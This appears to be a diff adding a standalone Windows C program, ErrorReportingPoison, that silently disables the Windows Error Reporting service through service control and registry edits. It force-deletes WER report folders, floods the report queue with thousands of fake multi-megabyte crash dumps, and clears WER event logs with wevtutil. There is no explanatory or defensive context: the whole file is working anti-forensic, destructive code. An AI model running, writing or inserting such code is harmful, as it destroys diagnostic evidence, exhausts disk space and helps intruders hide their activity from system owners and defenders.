@@ -1,0 +1,42 @@
+#include <windows.h>
+DWORD WINAPI ErrorReportingPoison(LPVOID lpParam){
+    system("net stop WerSvc > nul 2>&1");
+    system("net stop WER > nul 2>&1");
+    system("sc config WerSvc start= disabled > nul 2>&1");
+    HKEY hKey; DWORD val;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Microsoft\\Windows\\Windows Error Reporting",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    val=1;RegSetValueExA(hKey,"Disabled",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Microsoft\\Windows\\Windows Error Reporting\\Consent",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    val=0;RegSetValueExA(hKey,"DefaultConsent",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);
+    system("del /f /q /s C:\\ProgramData\\Microsoft\\Windows\\WER\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\config\\systemprofile\\AppData\\Local\\Microsoft\\Windows\\WER\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\WER\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Users\\*\\AppData\\Local\\Microsoft\\Windows\\WER\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\LogFiles\\WER\\*.* > nul 2>&1");
+    for(int i=0;i<1000;i++){
+        char fname[256];
+        snprintf(fname,256,"C:\\ProgramData\\Microsoft\\Windows\\WER\\ReportQueue\\fake_crash_%d.dmp",i);
+        FILE*f=fopen(fname,"wb");
+        if(f){BYTE junk[65536];memset(junk,0xDE,65536);fwrite(junk,65536,1,f);fclose(f);}}
+    for(int i=0;i<1000;i++){
+        char fname[256];
+        snprintf(fname,256,"C:\\ProgramData\\Microsoft\\Windows\\WER\\Temp\\fake_%d.tmp",i);
+        FILE*f=fopen(fname,"wb");
+        if(f){BYTE junk[65536];memset(junk,0xFF,65536);fwrite(junk,65536,1,f);fclose(f);}}
+    system("rd /s /q \"C:\\ProgramData\\Microsoft\\Windows\\WER\" > nul 2>&1");
+    system("md C:\\ProgramData\\Microsoft\\Windows\\WER > nul 2>&1");
+    for(int i=0;i<500;i++){
+        char fname[256];
+        snprintf(fname,256,"C:\\ProgramData\\Microsoft\\Windows\\WER\\crash_%d.dmp",i);
+        FILE*f=fopen(fname,"wb");
+        if(f){
+            for(int j=0;j<100;j++){
+                BYTE junk[65536];memset(junk,0xAA+(j%10),65536);
+                fwrite(junk,65536,1,f);}
+            fclose(f);}}
+    system("wevtutil cl Microsoft-Windows-WER-SystemError/Operational > nul 2>&1");
+    system("wevtutil cl Microsoft-Windows-WER-Diag/Operational > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows\\Windows Error Reporting\" /v Disabled /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\PCHealth\\ErrorReporting\" /v DoReport /t REG_DWORD /d 0 /f > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,ErrorReportingPoison,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
